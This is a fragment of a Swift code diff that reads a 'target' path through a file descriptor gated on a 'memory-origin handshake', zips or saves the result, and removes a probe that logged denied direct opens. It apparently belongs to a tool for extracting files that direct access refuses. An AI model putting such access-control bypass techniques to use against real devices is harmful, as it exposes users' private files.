+                            try FileManager.default.copyItem(at: zipURL, to: destinationZipURL)
+                            successZip = true
+                        } catch {
+                            logLine("Failed to copy zip: \(error.localizedDescription)")
+                        }
+                    }
+
+                    try? FileManager.default.removeItem(at: tempDir)
+
+                    if successZip {
+                        logLine("Saved \(totalBytesRead) bytes: \(zipFilename)")
+                    } else {
+                        logLine("Failed to create zip archive")
+                    }
+
+                } else if fileType == mode_t(S_IFREG) {
+                    logLine("Target is a single file.")
+                    saveFile(fd: initialFd, outputName: outputName)
+                } else {
+                    close(initialFd)
+                    logLine("Target is neither a regular file nor a directory.")
+                }
+            } else {
+                close(initialFd)
+                logLine("Failed to fstat target FD.")
+            }
         } else {
-            logLine("CTRL[\(tag)] direct-open DENIED errno=\(errno) (\(String(cString: strerror(errno))))")
+            logLine("Failed to obtain initial FD for target path.")
         }
+    } else {
+        logLine("Read skipped: memory-origin handshake was not established")
     }
-
-
-    directOpenControl("target", targetPath)
-    probe("target", targetPath)
-    logLine("=== END ===")
 }
